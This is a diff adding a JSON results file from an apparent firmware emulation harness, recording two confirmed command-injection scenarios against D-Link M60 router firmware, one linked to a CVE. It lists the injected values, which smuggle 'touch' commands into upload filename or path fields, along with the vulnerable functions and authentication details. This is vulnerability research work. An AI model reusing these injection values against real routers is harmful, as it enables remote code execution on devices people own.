@@ -1,0 +1,68 @@
+{
+  "schema": "mango-m60-live-scenarios/1",
+  "target": "D-Link M60 A1 1.20.B02",
+  "binary_sha256": "a9062879a448dc756ca6319ef6f1432e0b41c83dd693fce4ef369c1f1ad69f9d",
+  "harness_note": "stock csman state restored from www.tgz; no memory patch used",
+  "all_passed": true,
+  "scenarios": {
+    "cve-2026-152164": {
+      "scenario": "cve-2026-152164-flupl-restore",
+      "cve": "CVE-2026-152164",
+      "status": "exec-confirmed",
+      "marker_hit": true,
+      "marker": "/home/vboxuser/m60-rootfs-extract/tmp/www3/x",
+      "passed": true,
+      "http": [
+        "HTTP/1.1 202 Accepted"
+      ],
+      "value": "`touch${IFS}x`.bin",
+      "function": "sub_34C90",
+      "harness": [],
+      "runtime_state": {
+        "kind": "m60_stock_csman_runtime",
+        "webroot": "/home/vboxuser/m60-rootfs-extract/tmp/www3",
+        "csman_files": [
+          "reset.dat",
+          "pre4.dat",
+          "pre7.dat"
+        ]
+      },
+      "auth": {
+        "kind": "dhmapi_login_request_cookie_uid",
+        "cookie_len": 24,
+        "harness_assisted": false
+      },
+      "binary_sha256": "a9062879a448dc756ca6319ef6f1432e0b41c83dd693fce4ef369c1f1ad69f9d",
+      "target": "D-Link M60 A1 1.20.B02"
+    },
+    "sub_367A0": {
+      "scenario": "sub_367A0-flupl-self-fpath",
+      "function": "sub_367A0",
+      "status": "exec-confirmed",
+      "marker_hit": true,
+      "marker": "/home/vboxuser/m60-rootfs-extract/tmp/www3/m60_self_pwn",
+      "passed": true,
+      "http": [
+        "HTTP/1.1 303 See Other"
+      ],
+      "value": "x;touch${IFS}m60_self_pwn",
+      "harness": [],
+      "runtime_state": {
+        "kind": "m60_stock_csman_runtime",
+        "webroot": "/home/vboxuser/m60-rootfs-extract/tmp/www3",
+        "csman_files": [
+          "reset.dat",
+          "pre4.dat",
+          "pre7.dat"
+        ]
+      },
+      "auth": {
+        "kind": "dhmapi_login_request_cookie_uid",
+        "cookie_len": 24,
+        "harness_assisted": false
+      },
+      "binary_sha256": "a9062879a448dc756ca6319ef6f1432e0b41c83dd693fce4ef369c1f1ad69f9d",
+      "target": "D-Link M60 A1 1.20.B02"
+    }
+  }
+}
